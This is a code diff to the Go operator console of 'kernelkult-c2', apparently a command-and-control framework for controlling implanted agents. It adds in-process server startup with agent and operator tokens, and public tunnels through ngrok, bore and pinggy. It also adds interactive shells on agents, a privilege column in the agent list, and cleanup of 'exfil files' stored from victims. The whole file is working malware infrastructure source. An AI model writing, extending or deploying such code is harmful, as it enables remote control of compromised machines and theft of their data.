@@ -3,10 +3,14 @@ package cli
 import (
 	"bufio"
 	"bytes"
+	"context"
+	"crypto/rand"
+	"encoding/hex"
 	"encoding/json"
 	"errors"
 	"fmt"
 	"io"
+	"log"
 	"net"
 	"net/http"
 	"os"
@@ -20,6 +24,7 @@ import (
 	"time"
 
 	"github.com/ash7x/kernelkult-c2/internal/agent"
+	"github.com/ash7x/kernelkult-c2/internal/server"
 )
 
 type TunnelConfig struct {
@@ -30,14 +35,15 @@ type TunnelConfig struct {
 }
 
 type C2Mode struct {
-	console   *Console
-	port      int
-	tunnel    TunnelConfig
-	serverCmd *exec.Cmd
-	tunnelCmd *exec.Cmd
-	logFile   *os.File
-	mu        sync.Mutex
-	db        *agent.DB
+	console       *Console
+	port          int
+	tunnel        TunnelConfig
+	httpSrv       *http.Server
+	tunnelCmd     *exec.Cmd
+	logFile       *os.File
+	mu            sync.Mutex
+	db            *agent.DB
+	operatorToken string // Fix #1: KK-Operator-Token parsed from log or generated
 }
 
 func NewC2Mode(c *Console) *C2Mode {
@@ -46,6 +52,36 @@ func NewC2Mode(c *Console) *C2Mode {
 		port:    5000,
 		tunnel:  TunnelConfig{Enabled: false, Type: "off"},
 	}
+}
+
+// adminPost sends an authenticated POST request to a local admin endpoint.
+// Fix #1: Injects KK-Operator-Token header for all operator-facing calls.
+func (m *C2Mode) adminPost(url string, payload interface{}) error {
+	body, _ := json.Marshal(payload)
+	req, err := http.NewRequest("POST", url, bytes.NewBuffer(body))
+	if err != nil {
+		return err
+	}
+	req.Header.Set("Content-Type", "application/json")
+	req.Header.Set("KK-Operator-Token", m.operatorToken)
+	client := &http.Client{Timeout: 5 * time.Second}
+	resp, err := client.Do(req)
+	if err != nil {
+		return err
+	}
+	resp.Body.Close()
+	return nil
+}
+
+// adminGet sends an authenticated GET request to a local admin endpoint.
+func (m *C2Mode) adminGet(url string) (*http.Response, error) {
+	req, err := http.NewRequest("GET", url, nil)
+	if err != nil {
+		return nil, err
+	}
+	req.Header.Set("KK-Operator-Token", m.operatorToken)
+	client := &http.Client{Timeout: 5 * time.Second}
+	return client.Do(req)
 }
 
 func (m *C2Mode) HandleCommand(line string) {
@@ -75,7 +111,11 @@ func (m *C2Mode) HandleCommand(line string) {
 	case line == "check agents":
 		m.checkAgents()
 	case cmd == "remove" && len(parts) >= 3 && parts[1] == "agent":
-		m.handleRemoveAgent(parts[2])
+		if parts[2] == "all" {
+			m.handleRemoveAllAgents()
+		} else {
+			m.handleRemoveAgent(parts[2])
+		}
 	case cmd == "use" && len(parts) >= 3 && parts[1] == "agent":
 		m.useAgent(parts[2])
 	case cmd == "back":
@@ -102,6 +142,7 @@ func (m *C2Mode) printHelp() {
   info                               Show current C2 configuration (port, tunnel)
   check agents                       List registered agents
   remove agent <id>                  Delete an agent and its data from the C2
+  remove agent all                   Delete ALL agents and all C2 data
   use agent <id>                     Enter interactive mode for an agent
   back                               Return to main mode
   help                               Show this help message`)
@@ -116,7 +157,7 @@ func (m *C2Mode) handleSetTunnel(parts []string) {
 
 	m.mu.Lock()
 	// 1. Check if server is running before even trying to set tunnel
-	if ttype != "off" && (m.serverCmd == nil || m.serverCmd.Process == nil) {
+	if ttype != "off" && m.httpSrv == nil {
 		m.mu.Unlock()
 		fmt.Println("[-] C2 server is not running. Start it first with 'start c2'")
 		return
@@ -220,18 +261,15 @@ func (m *C2Mode) handleTunnelStatus() {
 }
 
 func (m *C2Mode) handleStart(args []string) {
-	// 1. Check if server already tracked as running
 	m.mu.Lock()
-	if m.serverCmd != nil && m.serverCmd.Process != nil {
-		if err := m.serverCmd.Process.Signal(syscall.Signal(0)); err == nil {
-			m.mu.Unlock()
-			fmt.Println("[-] C2 server is already running.")
-			return
-		}
+	if m.httpSrv != nil {
+		m.mu.Unlock()
+		fmt.Println("[-] C2 server is already running.")
+		return
 	}
 	m.mu.Unlock()
 
-	// 2. Parse port
+	// 1. Parse port
 	port := 5000
 	for i, p := range args {
 		if p == "--port" && i+1 < len(args) {
@@ -242,17 +280,116 @@ func (m *C2Mode) handleStart(args []string) {
 		}
 	}
 
-	// 3. Check if port is physically busy
 	if m.isPortBusy(port) {
-		fmt.Printf("[-] Port %d is already in use by another process. Please stop it manually or use a different port.\n", port)
-		fmt.Println("[*] Hint: use 'lsof -i :port' to find the process.")
+		fmt.Printf("[-] Port %d is already in use.\n", port)
 		return
 	}
 
-	err := m.startInternal(args)
+	// 2. Setup Logging
+	logFile, err := os.OpenFile("c2.log", os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0666)
 	if err != nil {
-		fmt.Printf("[!] Failed to start C2: %v\n", err)
+		fmt.Printf("[!] Could not open c2.log: %v\n", err)
+		return
 	}
+	m.logFile = logFile
+
+	// Fix #40: Redirect global logger to c2.log to avoid console noise
+	log.SetOutput(logFile)
+
+	// 3. Initialize Tokens and Keys
+	agentToken := loadOrCreateToken("KK_AGENT_TOKEN")
+	operatorToken := loadOrCreateToken("KK_OPERATOR_TOKEN")
+	m.operatorToken = operatorToken
+	m.console.buildCfg.AgentToken = agentToken // Task #17: Auto-sync token to build mode
+
+	masterKey := loadOrCreateMasterKey(m.console.projectRoot)
+
+	// 4. Initialize Database
+	dbPath := filepath.Join(m.console.projectRoot, "kernelkult.db")
+	db, err := agent.InitDB(dbPath, masterKey)
+	if err != nil {
+		fmt.Printf("[!] Database initialization failed: %v\n", err)
+		logFile.Close()
+		return
+	}
+	m.db = db
+
+	// 5. Start Server Goroutine
+	srvLogger := log.New(logFile, "[SRV] ", log.LstdFlags)
+	srv := server.NewServer(db, agentToken, operatorToken, srvLogger)
+	addr := fmt.Sprintf("0.0.0.0:%d", port)
+
+	m.httpSrv = &http.Server{
+		Addr:    addr,
+		Handler: srv.Router,
+	}
+
+	fmt.Fprintf(logFile, "\n--- Session Started: %s ---\n", time.Now().Format(time.RFC3339))
+	fmt.Fprintf(logFile, "[+] Agent Token    (KK_AGENT_TOKEN):    %s\n", agentToken)
+	fmt.Fprintf(logFile, "[+] Operator Token (KK_OPERATOR_TOKEN): %s\n", operatorToken)
+	fmt.Fprintf(logFile, "[*] C2 API Server running on %s\n", addr)
+
+	go func() {
+		if err := m.httpSrv.ListenAndServe(); err != nil && err != http.ErrServerClosed {
+			fmt.Printf("\n[!] C2 Server Error: %v\n", err)
+		}
+	}()
+
+	m.port = port
+	m.console.c2Port = port
+
+	fmt.Printf("[*] C2 process initialized in-process on port %d.\n", port)
+	fmt.Printf("[+] Agent Token: %s...\n", agentToken[:8])
+	fmt.Println("[*] Logs being written to c2.log")
+
+	// Start health worker (Task #29: Faster pruning for Lab Mode)
+	go func() {
+		ticker := time.NewTicker(60 * time.Second)
+		defer ticker.Stop()
+		for range ticker.C {
+			m.mu.Lock()
+			if m.db == nil {
+				m.mu.Unlock()
+				return
+			}
+			pruned, _ := m.db.PruneStaleAgents(2 * time.Minute)
+			if pruned > 0 {
+				log.Printf("[*] Pruned %d stale agents (2m timeout)", pruned)
+			}
+			m.mu.Unlock()
+		}
+	}()
+
+	if m.tunnel.Enabled {
+		go func() {
+			if err := m.startTunnelUnsafe(); err != nil {
+				fmt.Printf("\n[-] Background tunnel failed: %v\nKernel@c2 ~ ", err)
+			}
+		}()
+	}
+}
+
+// loadOrCreateToken helper (moved from main.go logic)
+func loadOrCreateToken(envKey string) string {
+	if val := os.Getenv(envKey); val != "" {
+		return val
+	}
+	b := make([]byte, 32)
+	rand.Read(b)
+	return hex.EncodeToString(b)
+}
+
+// loadOrCreateMasterKey helper (moved from main.go logic)
+func loadOrCreateMasterKey(root string) []byte {
+	keyPath := filepath.Join(root, "keys", "master.key")
+	os.MkdirAll(filepath.Join(root, "keys"), 0700)
+	if data, err := os.ReadFile(keyPath); err == nil && len(data) == 32 {
+		return data
+	}
+	key := make([]byte, 32)
+	rand.Read(key)
+	os.WriteFile(keyPath, key, 0600)
+	return key
 }
 
 func (m *C2Mode) isPortBusy(port int) bool {
@@ -262,68 +399,6 @@ func (m *C2Mode) isPortBusy(port int) bool {
 	}
 	ln.Close()
 	return false
-}
-
-func (m *C2Mode) startInternal(args []string) error {
-	m.mu.Lock()
-	defer m.mu.Unlock()
-
-	// Parse port again for internal state
-	port := 5000
-	for i, p := range args {
-		if p == "--port" && i+1 < len(args) {
-			pVal, err := strconv.Atoi(args[i+1])
-			if err == nil {
-				port = pVal
-			}
-		}
-	}
-	m.port = port
-	m.console.c2Port = port // sync with console for agent mode URL
-
-	logFile, err := os.OpenFile("c2.log", os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0666)
-	if err != nil {
-		return fmt.Errorf("could not open c2.log: %v", err)
-	}
-	m.logFile = logFile
-
-	// Need to find the kernelkult-c2 binary
-	exePath := filepath.Join(m.console.projectRoot, "dist", "kernelkult-c2")
-	if _, err := os.Stat(exePath); os.IsNotExist(err) {
-		exePath = "./dist/kernelkult-c2" // fallback
-	}
-
-	cmd := exec.Command(exePath, "--port", strconv.Itoa(port), "-server")
-	cmd.Stdout = logFile
-	cmd.Stderr = logFile
-	cmd.Dir = m.console.projectRoot
-
-	if err := cmd.Start(); err != nil {
-		logFile.Close()
-		return fmt.Errorf("exec error: %v", err)
-	}
-
-	m.serverCmd = cmd
-	fmt.Printf("[*] C2 server API started on port %d (PID %d)\n", port, cmd.Process.Pid)
-	fmt.Println("[*] Logs: c2.log")
-
-	// Init DB connection for CLI reader
-	dbPath := filepath.Join(m.console.projectRoot, "kernelkult.db")
-	db, err := agent.InitDB(dbPath)
-	if err != nil {
-		return fmt.Errorf("failed to open database for CLI: %v", err)
-	}
-	m.db = db
-
-	if m.tunnel.Enabled {
-		go func() {
-			if err := m.startTunnelUnsafe(); err != nil {
-				fmt.Printf("\n[-] Background tunnel failed: %v\nKernel@c2 ~ ", err)
-			}
-		}()
-	}
-
-	return nil
 }
 
 func (m *C2Mode) startTunnelUnsafe() error {
@@ -361,11 +436,20 @@ func (m *C2Mode) startTunnelUnsafe() error {
 		cmd.Env = append(os.Environ(), "RUST_LOG=info")
 
 	case "ngrok":
+		// Find ngrok binary: check ./bin/ngrok, ~/bin/ngrok, then PATH
+		ngrokPath := "./bin/ngrok"
+		if _, err := os.Stat(ngrokPath); os.IsNotExist(err) {
+			homeDir, _ := os.UserHomeDir()
+			ngrokPath = filepath.Join(homeDir, "bin", "ngrok")
+			if _, err := os.Stat(ngrokPath); os.IsNotExist(err) {
+				ngrokPath = "ngrok" // fallback to PATH
+			}
+		}
 		args := []string{"http", strconv.Itoa(port), "--log=stdout"}
 		if value != "" {
 			args = append(args, "--authtoken", value)
 		}
-		cmd = exec.Command("ngrok", args...)
+		cmd = exec.Command(ngrokPath, args...)
 
 	default:
 		return fmt.Errorf("unknown tunnel type: %s", ttype)
@@ -394,7 +478,7 @@ func (m *C2Mode) startTunnelUnsafe() error {
 	urlChan := make(chan string, 10)
 	errChan := make(chan string, 1)
 	ansiRegex := regexp.MustCompile(`\x1b\[[0-9;]*m`)
-	boreRegex := regexp.MustCompile(`(?:listening at|remote forwarding at) ([a-zA-Z0-9.-]+(?::[0-9]+)?)`)
+	boreRegex := regexp.MustCompile(`(?i)(?:listening at|remote forwarding at)[^0-9a-zA-Z]*([a-zA-Z0-9.-]+:[0-9]+)`)
 	pinggyRegex := regexp.MustCompile(`https?://[a-zA-Z0-9.-]+\.pinggy\.(link|mobi|io)`)
 	ngrokRegex := regexp.MustCompile(`url=(https://[a-zA-Z0-9-]+\.ngrok\.io|https://[a-zA-Z0-9-]+\.ngrok-free\.app)`)
 
@@ -427,8 +511,7 @@ func (m *C2Mode) startTunnelUnsafe() error {
 					case urlChan <- url:
 					default:
 					}
-				}
-				if strings.Contains(cleanLine, "is not available") || strings.Contains(cleanLine, "Permission denied") {
+				} else if strings.Contains(cleanLine, "is not available") || strings.Contains(cleanLine, "Permission denied") {
 					select {
 					case errChan <- cleanLine:
 					default:
@@ -496,7 +579,7 @@ func (m *C2Mode) stopTunnelUnsafe() {
 
 func (m *C2Mode) handleStop() {
 	m.mu.Lock()
-	active := (m.serverCmd != nil) || (m.tunnelCmd != nil)
+	active := (m.httpSrv != nil) || (m.tunnelCmd != nil)
 	m.mu.Unlock()
 
 	if !active {
@@ -512,19 +595,23 @@ func (m *C2Mode) StopAll() {
 	m.mu.Lock()
 	defer m.mu.Unlock()
 
-	if m.serverCmd != nil && m.serverCmd.Process != nil {
-		m.serverCmd.Process.Kill()
-		m.serverCmd.Wait()
-		m.serverCmd = nil
+	if m.httpSrv != nil {
+		ctx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
+		defer cancel()
+		m.httpSrv.Shutdown(ctx)
+		m.httpSrv = nil
+
 		if m.logFile != nil {
 			m.logFile.Close()
 			m.logFile = nil
+			// Fix #41: Reset logger to stderr when server is stopped
+			log.SetOutput(os.Stderr)
 		}
 		if m.db != nil {
 			m.db.Close()
 			m.db = nil
 		}
-		fmt.Println("[+] C2 server process stopped.")
+		fmt.Println("[+] C2 server stopped.")
 	}
 }
 
@@ -534,12 +621,8 @@ func (m *C2Mode) handleStatus() {
 
 	fmt.Println("\n  Server Status:")
 	fmt.Println("  --------------")
-	if m.serverCmd != nil && m.serverCmd.Process != nil {
-		if err := m.serverCmd.Process.Signal(syscall.Signal(0)); err == nil {
-			fmt.Printf("  C2 Server : RUNNING (PID %d) on port %d\n", m.serverCmd.Process.Pid, m.port)
-		} else {
-			fmt.Println("  C2 Server : DEAD (process not responding)")
-		}
+	if m.httpSrv != nil {
+		fmt.Printf("  C2 Server : RUNNING (In-Process) on port %d\n", m.port)
 	} else {
 		fmt.Println("  C2 Server : STOPPED")
 	}
@@ -614,12 +697,12 @@ func (m *C2Mode) checkAgents() {
 		return
 	}
 
-	fmt.Printf("\n  %-20s %-10s %-20s %-10s %s\n", "ID", "OS", "HOSTNAME", "STATUS", "LAST SEEN")
-	fmt.Printf("  %-20s %-10s %-20s %-10s %s\n", "----", "----", "--------", "------", "---------")
+	fmt.Printf("\n  %-20s %-10s %-12s %-8s %-10s %s\n", "ID", "OS", "HOSTNAME", "PRIV", "STATUS", "LAST SEEN")
+	fmt.Printf("  %-20s %-10s %-12s %-8s %-10s %s\n", "----", "----", "--------", "----", "------", "---------")
 	for _, a := range agents {
-		fmt.Printf("  %-20s %-10s %-20s %-10s %s\n",
-			a.ID, a.OS, a.Hostname, a.Status,
-			a.LastSeen.Format("2006-01-02 15:04:05"))
+		fmt.Printf("  %-20s %-10s %-12s %-8s %-10s %s\n",
+			a.ID, a.OS, a.Hostname, a.Integrity, a.Status,
+			a.LastSeen.Local().Format("2006-01-02 15:04:05"))
 	}
 	fmt.Println()
 }
@@ -640,15 +723,18 @@ func (m *C2Mode) useAgent(agentID string) {
 	}
 
 	m.console.activeAgent = a.ID
+	m.console.waiting = true // Task #22: Start spinner immediately
 	fmt.Printf("[*] Entering interactive mode for agent %s (%s / %s).\n", a.ID, a.OS, a.Hostname)
 
-	// 1. Queue shell start in DB for agent to pick up
+	// 1. Clear any pending shell commands and queue a fresh one
+	m.db.ClearPendingCommandsOfType(a.ID, "shell")
 	db.QueueCommand(a.ID, "shell", "")
 
-	// 2. Notify background server to prepare shell buffers
+	// 2. Notify background server to prepare shell buffers (Fix #1: use authenticated adminPost)
 	c2URL := fmt.Sprintf("http://127.0.0.1:%d/admin/shell/start", m.port)
-	body, _ := json.Marshal(map[string]string{"agent_id": a.ID})
-	http.Post(c2URL, "application/json", bytes.NewBuffer(body))
+	if err := m.adminPost(c2URL, map[string]string{"agent_id": a.ID}); err != nil {
+		fmt.Printf("[!] Shell init warning: %v\n", err)
+	}
 
 	m.console.setMode(ModeAgent)
 }
@@ -670,10 +756,61 @@ func (m *C2Mode) handleRemoveAgent(agentID string) {
 		return
 	}
 
-	if err := db.DeleteAgent(agentID); err != nil {
+	// Fix #12: DeleteAgent now returns list of exfil file paths for disk cleanup
+	exfilFiles, err := db.DeleteAgent(agentID)
+	if err != nil {
 		fmt.Printf("[!] Failed to delete agent %s: %v\n", agentID, err)
 		return
 	}
 
+	// Remove exfil files from disk
+	offeringsDir := filepath.Join(m.console.projectRoot, "offerings")
+	for _, fp := range exfilFiles {
+		fulPath := filepath.Join(offeringsDir, filepath.Base(fp))
+		if err := os.Remove(fulPath); err == nil {
+			fmt.Printf("[*] Deleted exfil file: %s\n", filepath.Base(fp))
+		}
+	}
+	// Also remove any offerings files prefixed with this agent ID
+	if entries, err := os.ReadDir(offeringsDir); err == nil {
+		for _, e := range entries {
+			if strings.HasPrefix(e.Name(), agentID+"_") {
+				os.Remove(filepath.Join(offeringsDir, e.Name()))
+				fmt.Printf("[*] Deleted exfil file: %s\n", e.Name())
+			}
+		}
+	}
+
 	fmt.Printf("[+] Agent %s and all associated data purged successfully.\n", agentID)
+}
+
+func (m *C2Mode) handleRemoveAllAgents() {
+	m.mu.Lock()
+	db := m.db
+	m.mu.Unlock()
+
+	if db == nil {
+		fmt.Println("[-] C2 server is not running. Use 'start c2' first.")
+		return
+	}
+
+	// Double check with user via readline for consistency
+	prompt := "[!] WARNING: This will delete ALL agents and data. Are you sure? (y/n): "
+	m.console.rl.SetPrompt(prompt)
+	confirm, err := m.console.rl.Readline()
+
+	// Restore C2 prompt
+	m.console.rl.SetPrompt("Kernel@c2 ~ ")
+
+	if err != nil || strings.ToLower(strings.TrimSpace(confirm)) != "y" {
+		fmt.Println("[*] Operation cancelled.")
+		return
+	}
+
+	if err := db.DeleteAllAgents(); err != nil {
+		fmt.Printf("[!] Failed to delete all agents: %v\n", err)
+		return
+	}
+
+	fmt.Println("[+] ALL agents and associated data purged successfully.")
 }
